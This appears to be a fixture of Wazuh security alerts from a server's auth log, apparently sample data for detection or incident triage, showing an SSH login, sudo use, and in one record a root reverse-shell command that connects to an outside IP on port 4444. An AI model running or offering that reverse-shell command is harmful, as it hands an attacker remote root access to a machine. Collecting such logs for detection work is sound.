@@ -1,0 +1,669 @@
+[
+  {
+    "@timestamp": "2026-12-29T14:33:01.965Z",
+    "agent": {
+      "id": "011",
+      "ip": "10.20.30.14",
+      "name": "web-01"
+    },
+    "data": {
+      "dstuser": "omar",
+      "srcip": "10.20.30.56",
+      "srcport": "50170"
+    },
+    "decoder": {
+      "name": "sshd",
+      "parent": "sshd"
+    },
+    "full_log": "2026-12-29T14:33:00.000000+00:00 web-01 sshd[23563]: Accepted password for omar from 10.20.30.56 port 50170 ssh2",
+    "id": "1798554781.8463",
+    "input": {
+      "type": "log"
+    },
+    "location": "/var/log/auth.log",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "2026-12-29T14:33:00.000000+00:00"
+    },
+    "rule": {
+      "description": "sshd: authentication success.",
+      "firedtimes": 1,
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "gpg13": [
+        "7.1",
+        "7.2"
+      ],
+      "groups": [
+        "syslog",
+        "sshd",
+        "authentication_success"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "id": "5715",
+      "level": 3,
+      "mail": false,
+      "mitre": {
+        "id": [
+          "T1078",
+          "T1021"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access",
+          "Lateral Movement"
+        ],
+        "technique": [
+          "Valid Accounts",
+          "Remote Services"
+        ]
+      },
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "timestamp": "2026-12-29T14:33:01.965+0000"
+  },
+  {
+    "@timestamp": "2026-12-29T14:33:01.965Z",
+    "agent": {
+      "id": "011",
+      "ip": "10.20.30.14",
+      "name": "web-01"
+    },
+    "data": {
+      "dstuser": "omar",
+      "srcuser": "omar",
+      "uid": "0"
+    },
+    "decoder": {
+      "name": "pam",
+      "parent": "pam"
+    },
+    "full_log": "2026-12-29T14:33:00.002000+00:00 web-01 sshd[23563]: pam_unix(sshd:session): session opened for user omar(uid=1006) by omar(uid=0)",
+    "id": "1798554781.8920",
+    "input": {
+      "type": "log"
+    },
+    "location": "/var/log/auth.log",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "2026-12-29T14:33:00.002000+00:00"
+    },
+    "rule": {
+      "description": "PAM: Login session opened.",
+      "firedtimes": 1,
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ],
+      "groups": [
+        "pam",
+        "syslog",
+        "authentication_success"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "id": "5501",
+      "level": 3,
+      "mail": false,
+      "mitre": {
+        "id": [
+          "T1078"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ],
+        "technique": [
+          "Valid Accounts"
+        ]
+      },
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "timestamp": "2026-12-29T14:33:01.965+0000"
+  },
+  {
+    "@timestamp": "2026-12-29T14:33:46.965Z",
+    "agent": {
+      "id": "011",
+      "ip": "10.20.30.14",
+      "name": "web-01"
+    },
+    "data": {
+      "command": "/usr/bin/systemctl status nginx",
+      "dstuser": "root",
+      "pwd": "/home/omar",
+      "srcuser": "omar"
+    },
+    "decoder": {
+      "ftscomment": "First time user executed the sudo command",
+      "name": "sudo",
+      "parent": "sudo"
+    },
+    "full_log": "2026-12-29T14:33:45.000000+00:00 web-01 sudo:     omar : PWD=/home/omar ; USER=root ; COMMAND=/usr/bin/systemctl status nginx",
+    "id": "1798554826.9362",
+    "input": {
+      "type": "log"
+    },
+    "location": "/var/log/auth.log",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "predecoder": {
+      "program_name": "sudo",
+      "timestamp": "2026-12-29T14:33:45.000000+00:00"
+    },
+    "rule": {
+      "description": "Successful sudo to ROOT executed.",
+      "firedtimes": 6,
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "gpg13": [
+        "7.6",
+        "7.8",
+        "7.13"
+      ],
+      "groups": [
+        "syslog",
+        "sudo"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "id": "5402",
+      "level": 3,
+      "mail": false,
+      "mitre": {
+        "id": [
+          "T1548.003"
+        ],
+        "tactic": [
+          "Privilege Escalation",
+          "Defense Evasion"
+        ],
+        "technique": [
+          "Sudo and Sudo Caching"
+        ]
+      },
+      "nist_800_53": [
+        "AU.14",
+        "AC.7",
+        "AC.6"
+      ],
+      "pci_dss": [
+        "10.2.5",
+        "10.2.2"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "timestamp": "2026-12-29T14:33:46.965+0000"
+  },
+  {
+    "@timestamp": "2026-12-29T14:33:46.965Z",
+    "agent": {
+      "id": "011",
+      "ip": "10.20.30.14",
+      "name": "web-01"
+    },
+    "data": {
+      "dstuser": "root",
+      "srcuser": "omar",
+      "uid": "1006"
+    },
+    "decoder": {
+      "name": "pam",
+      "parent": "pam"
+    },
+    "full_log": "2026-12-29T14:33:45.000500+00:00 web-01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by omar(uid=1006)",
+    "id": "1798554826.9877",
+    "input": {
+      "type": "log"
+    },
+    "location": "/var/log/auth.log",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "predecoder": {
+      "program_name": "sudo",
+      "timestamp": "2026-12-29T14:33:45.000500+00:00"
+    },
+    "rule": {
+      "description": "PAM: Login session opened.",
+      "firedtimes": 2,
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ],
+      "groups": [
+        "pam",
+        "syslog",
+        "authentication_success"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "id": "5501",
+      "level": 3,
+      "mail": false,
+      "mitre": {
+        "id": [
+          "T1078"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ],
+        "technique": [
+          "Valid Accounts"
+        ]
+      },
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "timestamp": "2026-12-29T14:33:46.965+0000"
+  },
+  {
+    "@timestamp": "2026-12-29T14:33:46.965Z",
+    "agent": {
+      "id": "011",
+      "ip": "10.20.30.14",
+      "name": "web-01"
+    },
+    "data": {
+      "dstuser": "root"
+    },
+    "decoder": {
+      "name": "pam",
+      "parent": "pam"
+    },
+    "full_log": "2026-12-29T14:33:45.003500+00:00 web-01 sudo: pam_unix(sudo:session): session closed for user root",
+    "id": "1798554826.10315",
+    "input": {
+      "type": "log"
+    },
+    "location": "/var/log/auth.log",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "predecoder": {
+      "program_name": "sudo",
+      "timestamp": "2026-12-29T14:33:45.003500+00:00"
+    },
+    "rule": {
+      "description": "PAM: Login session closed.",
+      "firedtimes": 1,
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ],
+      "groups": [
+        "pam",
+        "syslog"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "id": "5502",
+      "level": 3,
+      "mail": false,
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "timestamp": "2026-12-29T14:33:46.965+0000"
+  },
+  {
+    "@timestamp": "2026-12-29T14:39:41.965Z",
+    "agent": {
+      "id": "011",
+      "ip": "10.20.30.14",
+      "name": "web-01"
+    },
+    "data": {
+      "command": "/usr/bin/bash -c bash -i >& /dev/tcp/198.51.100.177/4444 0>&1",
+      "dstuser": "root",
+      "pwd": "/home/omar",
+      "srcuser": "omar"
+    },
+    "decoder": {
+      "ftscomment": "First time user executed the sudo command",
+      "name": "sudo",
+      "parent": "sudo"
+    },
+    "full_log": "2026-12-29T14:39:40.000000+00:00 web-01 sudo:     omar : PWD=/home/omar ; USER=root ; COMMAND=/usr/bin/bash -c bash -i >& /dev/tcp/198.51.100.177/4444 0>&1",
+    "id": "1798555181.10696",
+    "input": {
+      "type": "log"
+    },
+    "location": "/var/log/auth.log",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "predecoder": {
+      "program_name": "sudo",
+      "timestamp": "2026-12-29T14:39:40.000000+00:00"
+    },
+    "rule": {
+      "description": "Successful sudo to ROOT executed.",
+      "firedtimes": 7,
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "gpg13": [
+        "7.6",
+        "7.8",
+        "7.13"
+      ],
+      "groups": [
+        "syslog",
+        "sudo"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "id": "5402",
+      "level": 3,
+      "mail": false,
+      "mitre": {
+        "id": [
+          "T1548.003"
+        ],
+        "tactic": [
+          "Privilege Escalation",
+          "Defense Evasion"
+        ],
+        "technique": [
+          "Sudo and Sudo Caching"
+        ]
+      },
+      "nist_800_53": [
+        "AU.14",
+        "AC.7",
+        "AC.6"
+      ],
+      "pci_dss": [
+        "10.2.5",
+        "10.2.2"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "timestamp": "2026-12-29T14:39:41.965+0000"
+  },
+  {
+    "@timestamp": "2026-12-29T14:39:41.965Z",
+    "agent": {
+      "id": "011",
+      "ip": "10.20.30.14",
+      "name": "web-01"
+    },
+    "data": {
+      "dstuser": "root",
+      "srcuser": "omar",
+      "uid": "1006"
+    },
+    "decoder": {
+      "name": "pam",
+      "parent": "pam"
+    },
+    "full_log": "2026-12-29T14:39:40.000500+00:00 web-01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by omar(uid=1006)",
+    "id": "1798555181.11272",
+    "input": {
+      "type": "log"
+    },
+    "location": "/var/log/auth.log",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "predecoder": {
+      "program_name": "sudo",
+      "timestamp": "2026-12-29T14:39:40.000500+00:00"
+    },
+    "rule": {
+      "description": "PAM: Login session opened.",
+      "firedtimes": 3,
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ],
+      "groups": [
+        "pam",
+        "syslog",
+        "authentication_success"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "id": "5501",
+      "level": 3,
+      "mail": false,
+      "mitre": {
+        "id": [
+          "T1078"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ],
+        "technique": [
+          "Valid Accounts"
+        ]
+      },
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "timestamp": "2026-12-29T14:39:41.965+0000"
+  },
+  {
+    "@timestamp": "2026-12-29T15:11:20.965Z",
+    "agent": {
+      "id": "011",
+      "ip": "10.20.30.14",
+      "name": "web-01"
+    },
+    "data": {
+      "dstuser": "root"
+    },
+    "decoder": {
+      "name": "pam",
+      "parent": "pam"
+    },
+    "full_log": "2026-12-29T15:11:20.000500+00:00 web-01 sudo: pam_unix(sudo:session): session closed for user root",
+    "id": "1798557080.11711",
+    "input": {
+      "type": "log"
+    },
+    "location": "/var/log/auth.log",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "predecoder": {
+      "program_name": "sudo",
+      "timestamp": "2026-12-29T15:11:20.000500+00:00"
+    },
+    "rule": {
+      "description": "PAM: Login session closed.",
+      "firedtimes": 2,
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ],
+      "groups": [
+        "pam",
+        "syslog"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "id": "5502",
+      "level": 3,
+      "mail": false,
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "timestamp": "2026-12-29T15:11:20.965+0000"
+  },
+  {
+    "@timestamp": "2026-12-29T15:23:01.966Z",
+    "agent": {
+      "id": "011",
+      "ip": "10.20.30.14",
+      "name": "web-01"
+    },
+    "data": {
+      "dstuser": "omar"
+    },
+    "decoder": {
+      "name": "pam",
+      "parent": "pam"
+    },
+    "full_log": "2026-12-29T15:23:00.002000+00:00 web-01 sshd[23563]: pam_unix(sshd:session): session closed for user omar",
+    "id": "1798557781.14812",
+    "input": {
+      "type": "log"
+    },
+    "location": "/var/log/auth.log",
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "2026-12-29T15:23:00.002000+00:00"
+    },
+    "rule": {
+      "description": "PAM: Login session closed.",
+      "firedtimes": 3,
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ],
+      "groups": [
+        "pam",
+        "syslog"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "id": "5502",
+      "level": 3,
+      "mail": false,
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ]
+    },
+    "timestamp": "2026-12-29T15:23:01.966+0000"
+  }
+]
